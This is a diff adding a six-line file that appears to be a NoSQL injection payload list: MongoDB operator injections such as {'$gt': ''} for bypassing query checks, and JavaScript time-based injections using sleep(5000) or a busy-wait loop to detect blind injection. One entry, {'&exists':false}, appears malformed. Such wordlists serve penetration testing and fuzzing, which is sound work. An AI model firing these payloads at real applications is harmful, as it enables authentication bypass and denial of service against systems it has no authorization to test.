@@ -1,0 +1,6 @@
+{"$gt": ""}
+';sleep(5000);
+';sleep(5000);'
+';sleep(5000);+'
+';it=new%20Date();do{pt=new%20Date();}while(pt-it<5000);
+{"&exists":false}
